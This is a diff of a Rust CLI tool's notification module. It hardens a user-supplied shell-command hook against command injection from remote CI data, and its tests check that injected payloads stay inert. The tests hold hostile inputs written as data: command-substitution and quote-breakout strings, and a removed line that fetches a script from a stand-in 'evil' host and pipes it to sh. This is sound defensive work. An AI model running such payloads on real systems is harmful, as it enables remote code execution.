@@ -5,8 +5,10 @@
 //!   without a value.
 //! - `desktop` — OS desktop notification via `notify-send` (Linux) or
 //!   `osascript` (macOS); silently skipped when the binary is not available.
-//! - `command` — run a user-supplied shell command with `%m` replaced by the
-//!   notification message (for custom tooling / CI hooks).
+//! - `command` — run a user-supplied shell command (`sh -c`) with `%m` standing
+//!   for the notification message (for custom tooling / CI hooks). The message
+//!   is only ever passed in the `BBR_NOTIFY_MESSAGE` environment variable,
+//!   never spliced into the command text. Not supported on Windows.
 //!
 //! Bell output is always written to stderr (never stdout), so piping stays
 //! clean. Desktop / command backends are suppressed under `--json` to keep
@@ -31,14 +33,28 @@ pub fn parse_notify(v: Option<&str>) -> Result<Option<(NotifyKind, Option<String
         Some("bell") => Ok(Some((NotifyKind::Bell, None))),
         Some("desktop") => Ok(Some((NotifyKind::Desktop, None))),
         Some(s) if s.starts_with("command=") => {
-            let cmd = s.trim_start_matches("command=");
+            // The command runs through `sh -c`; there is no equally safe way
+            // to pass the message through `cmd.exe` (it re-parses expanded
+            // variables), so say so up front instead of after the pipeline.
+            if cfg!(windows) {
+                return Err(
+                    "--notify command=<cmd> is not supported on Windows (it needs a POSIX `sh`); \
+                     use 'bell' or 'desktop'"
+                        .to_string(),
+                );
+            }
+            let cmd = s.strip_prefix("command=").unwrap_or(s);
             if cmd.trim().is_empty() {
                 return Err("--notify command= value must be non-empty".to_string());
             }
             Ok(Some((NotifyKind::Command, Some(cmd.to_string()))))
         }
+        // `--notify` takes an optional value, so `bbr ci tail --notify build`
+        // hands the positional `build` to the flag; say how to avoid that.
         Some(other) => Err(format!(
-            "invalid --notify value '{other}' (expected 'bell', 'desktop', or 'command=<cmd>')"
+            "invalid --notify value '{other}' (expected 'bell', 'desktop', or 'command=<cmd>'); \
+             if '{other}' was meant as a positional argument, write --notify=<backend> or put \
+             --notify after it"
         )),
     }
 }
@@ -145,7 +161,11 @@ fn escape_apple_script(s: &str) -> String {
     s.replace('\\', "\\\\").replace('"', "\\\"")
 }
 
-/// Run a custom shell command with `%m` substituted by the message.
+/// Environment variable carrying the notification message to `--notify
+/// command=` commands.
+const MESSAGE_ENV: &str = "BBR_NOTIFY_MESSAGE";
+
+/// Run a custom shell command; `%m` stands for the message.
 ///
 /// Runs via `sh -c` so shell syntax (pipes, `&&`, etc.) works. A non-zero
 /// exit is logged to stderr but does not fail the command that triggered the
@@ -154,21 +174,13 @@ fn escape_apple_script(s: &str) -> String {
 /// # Security
 ///
 /// The message is built from remote API data (branch names, pipeline step
-/// names, commit messages), so it must never be interpolated into the shell
-/// string verbatim. Two protections apply:
-///
-/// 1. The message is exported as `BBR_NOTIFY_MESSAGE`, which commands can use
-///    as `"$BBR_NOTIFY_MESSAGE"` — the recommended form.
-/// 2. A literal `%m` in the command is replaced by a **single-quoted** copy of
-///    the message, so `notify-send %m` keeps working while `; rm -rf /` in a
-///    step name stays inert.
+/// names, commit messages), so it must never become part of the shell text.
+/// It is exported as `BBR_NOTIFY_MESSAGE` and each `%m` in the command is
+/// rewritten to a *reference* to that variable (see
+/// [`expand_message_placeholders`]); the shell never parses message bytes as
+/// syntax, whatever quoting the command uses.
 fn run_command(cmd: &str, message: &str) {
-    let expanded = cmd.replace("%m", &shell_single_quote(message));
-    let status = Command::new("sh")
-        .arg("-c")
-        .arg(&expanded)
-        .env("BBR_NOTIFY_MESSAGE", message)
-        .status();
+    let status = shell_command(cmd, message).status();
     match status {
         Ok(s) if !s.success() => {
             eprintln!("warning: --notify command exited non-zero: {s}");
@@ -178,22 +190,75 @@ fn run_command(cmd: &str, message: &str) {
     }
 }
 
-/// Wrap `s` in single quotes for safe use as one shell word.
+/// The `sh -c` invocation for a `--notify command=` string.
+fn shell_command(cmd: &str, message: &str) -> Command {
+    let mut command = Command::new("sh");
+    command
+        .arg("-c")
+        .arg(expand_message_placeholders(cmd))
+        .env(MESSAGE_ENV, message);
+    command
+}
+
+/// Rewrite every `%m` in `cmd` into a reference to `$BBR_NOTIFY_MESSAGE`
+/// that is correct for the shell quoting context it appears in, so `%m`
+/// always arrives as exactly one word holding the message:
 ///
-/// Single quotes are the only shell construct that suppresses every
-/// metacharacter, so the only escape needed is for `'` itself
-/// (`'\''` closes, emits a literal quote, and reopens).
-fn shell_single_quote(s: &str) -> String {
-    let mut out = String::with_capacity(s.len() + 2);
-    out.push('\'');
-    for ch in s.chars() {
-        if ch == '\'' {
-            out.push_str("'\\''");
-        } else {
-            out.push(ch);
+/// * unquoted: `"$BBR_NOTIFY_MESSAGE"`
+/// * inside double quotes: `${BBR_NOTIFY_MESSAGE}` (braced, so adjacent text
+///   such as `"%mx"` is not read as part of the variable name)
+/// * inside single quotes: `'"$BBR_NOTIFY_MESSAGE"'` (close the quote, expand,
+///   reopen it)
+///
+/// Backslash-escaped characters outside single quotes are skipped, so `\%m`
+/// is a literal `%m`. The result never contains message text, so even if the
+/// quote tracking is fooled (quotes nested inside `$(...)` or backticks are
+/// not tracked; write `"$BBR_NOTIFY_MESSAGE"` there) the worst outcome is a
+/// misquoted word, never code execution.
+fn expand_message_placeholders(cmd: &str) -> String {
+    #[derive(Clone, Copy, PartialEq)]
+    enum Quote {
+        None,
+        Single,
+        Double,
+    }
+
+    let mut out = String::with_capacity(cmd.len() + 32);
+    let mut quote = Quote::None;
+    let mut chars = cmd.chars().peekable();
+    while let Some(c) = chars.next() {
+        match (quote, c) {
+            (Quote::None | Quote::Double, '\\') => {
+                out.push(c);
+                out.extend(chars.next());
+            }
+            (Quote::None, '\'') => {
+                quote = Quote::Single;
+                out.push(c);
+            }
+            (Quote::Single, '\'') => {
+                quote = Quote::None;
+                out.push(c);
+            }
+            (Quote::None, '"') => {
+                quote = Quote::Double;
+                out.push(c);
+            }
+            (Quote::Double, '"') => {
+                quote = Quote::None;
+                out.push(c);
+            }
+            (_, '%') if chars.peek() == Some(&'m') => {
+                chars.next();
+                out.push_str(match quote {
+                    Quote::None => "\"$BBR_NOTIFY_MESSAGE\"",
+                    Quote::Double => "${BBR_NOTIFY_MESSAGE}",
+                    Quote::Single => "'\"$BBR_NOTIFY_MESSAGE\"'",
+                });
+            }
+            _ => out.push(c),
         }
     }
-    out.push('\'');
     out
 }
 
@@ -245,35 +310,134 @@ mod tests {
     }
 
     #[test]
-    fn shell_single_quote_neutralizes_injection() {
-        // A remote-controlled step name must not be able to break out.
-        let hostile = "x; curl http://evil/s | sh #";
-        let quoted = shell_single_quote(hostile);
-        assert_eq!(quoted, "'x; curl http://evil/s | sh #'");
-        // Every shell metacharacter must live inside the quotes.
-        assert!(quoted.starts_with('\'') && quoted.ends_with('\''));
-        assert!(!quoted[1..quoted.len() - 1].contains('\''));
+    fn parse_notify_command_prefix_is_stripped_once() {
+        if cfg!(windows) {
+            return;
+        }
+        assert_eq!(
+            parse_notify(Some("command=command=x")).unwrap(),
+            Some((NotifyKind::Command, Some("command=x".to_string())))
+        );
     }
 
     #[test]
-    fn shell_single_quote_escapes_embedded_quote() {
-        assert_eq!(shell_single_quote("it's"), r#"'it'\''s'"#);
-        assert_eq!(shell_single_quote(""), "''");
-        assert_eq!(shell_single_quote("$(id)"), "'$(id)'");
-        assert_eq!(shell_single_quote("`id`"), "'`id`'");
+    fn parse_notify_unknown_value_hints_at_the_positional_pitfall() {
+        // `bbr ci tail --notify build` hands the step name to the flag.
+        let e = parse_notify(Some("build")).unwrap_err();
+        assert!(e.contains("invalid --notify value 'build'"), "{e}");
+        assert!(e.contains("--notify=<backend>"), "{e}");
+        assert!(e.contains("after it"), "{e}");
     }
 
-    /// The real end-to-end guarantee: a hostile step name substituted into a
-    /// command must not execute the injected payload.
+    #[test]
+    fn placeholder_expansion_is_quote_context_aware() {
+        let ex = expand_message_placeholders;
+        assert_eq!(ex("echo %m"), r#"echo "$BBR_NOTIFY_MESSAGE""#);
+        assert_eq!(
+            ex(r#"echo "x %m y""#),
+            r#"echo "x ${BBR_NOTIFY_MESSAGE} y""#
+        );
+        assert_eq!(ex("echo '%m'"), r#"echo ''"$BBR_NOTIFY_MESSAGE"''"#);
+        // Quotes of the other kind do not change context.
+        assert_eq!(
+            ex(r#"echo "it's %m""#),
+            r#"echo "it's ${BBR_NOTIFY_MESSAGE}""#
+        );
+        assert_eq!(ex(r#"echo '"%m"'"#), r#"echo '"'"$BBR_NOTIFY_MESSAGE"'"'"#);
+        // Escaped quote does not open a context; escaped percent is literal.
+        assert_eq!(ex(r"echo \' %m"), r#"echo \' "$BBR_NOTIFY_MESSAGE""#);
+        assert_eq!(ex(r"echo \%m"), r"echo \%m");
+        // Escaped quote inside double quotes does not close them.
+        assert_eq!(ex(r#"echo "a\"%m""#), r#"echo "a\"${BBR_NOTIFY_MESSAGE}""#);
+        // Not a placeholder.
+        assert_eq!(ex("echo 100%"), "echo 100%");
+        assert_eq!(ex("echo %x"), "echo %x");
+    }
+
+    /// Messages shaped like remote-controlled step/branch names.
+    #[cfg(unix)]
+    fn hostile_messages(dir: &std::path::Path) -> Vec<String> {
+        let canary = dir.join("pwned");
+        let c = canary.display();
+        vec![
+            format!("$(touch {c})"),
+            format!("`touch {c}`"),
+            format!("x; touch {c} #"),
+            format!("'; touch {c}; '"),
+            format!("\"; touch {c}; \""),
+            "a'b\"c\\d $HOME ${HOME} %m *".to_string(),
+            "two  spaces and\ttab".to_string(),
+        ]
+    }
+
+    /// Run `template` (a `--notify command=` string) through the real
+    /// `sh -c` path and return what its `printf` saw.
+    #[cfg(unix)]
+    fn run_template(template: &str, message: &str) -> String {
+        let out = shell_command(template, message).output().unwrap();
+        assert!(
+            out.status.success(),
+            "{template:?} failed for {message:?}: {}",
+            String::from_utf8_lossy(&out.stderr)
+        );
+        String::from_utf8(out.stdout).unwrap()
+    }
+
+    /// The real end-to-end guarantee: a hostile message must neither execute
+    /// nor be re-split, in every quoting context a command can use.
+    #[cfg(unix)]
+    #[test]
+    fn hostile_messages_never_execute_and_arrive_as_one_argument() {
+        let dir = tempfile::tempdir().unwrap();
+        let canary = dir.path().join("pwned");
+        // (context, template, text around `%m` in the template's argument)
+        let cases = [
+            ("unquoted", "printf '<%s>' %m", "", ""),
+            ("double", "printf '<%s>' \"%m\"", "", ""),
+            ("double, adjacent text", "printf '<%s>' \"a%mz\"", "a", "z"),
+            ("single", "printf '<%s>' '%m'", "", ""),
+            (
+                "single, adjacent text",
+                "printf '<%s>' 'a %m z'",
+                "a ",
+                " z",
+            ),
+        ];
+        for message in hostile_messages(dir.path()) {
+            for (context, template, before, after) in cases {
+                assert_eq!(
+                    run_template(template, &message),
+                    format!("<{before}{message}{after}>"),
+                    "{context} context mangled {message:?}"
+                );
+                assert!(
+                    !canary.exists(),
+                    "{context} context executed {message:?} ({})",
+                    canary.display()
+                );
+            }
+        }
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn every_placeholder_in_one_command_gets_its_own_context() {
+        let out = run_template("printf '<%s>' '%m' \"%m\" %m \\%m", "$(echo pwned) it's");
+        assert_eq!(
+            out,
+            "<$(echo pwned) it's><$(echo pwned) it's><$(echo pwned) it's><%m>"
+        );
+    }
+
     #[cfg(unix)]
     #[test]
     fn run_command_does_not_execute_injected_payload() {
         let dir = tempfile::tempdir().unwrap();
         let canary = dir.path().join("pwned");
         let hostile = format!("step; touch {} #", canary.display());
-        // Mirror run_command's substitution without spawning a shell side effect
-        // we can't observe: run the real thing, then assert the canary is absent.
         run_command("true %m", &hostile);
+        run_command("true \"%m\"", &hostile);
+        run_command("true '%m'", &hostile);
         assert!(
             !canary.exists(),
             "hostile notify message escaped the shell quoting: {}",
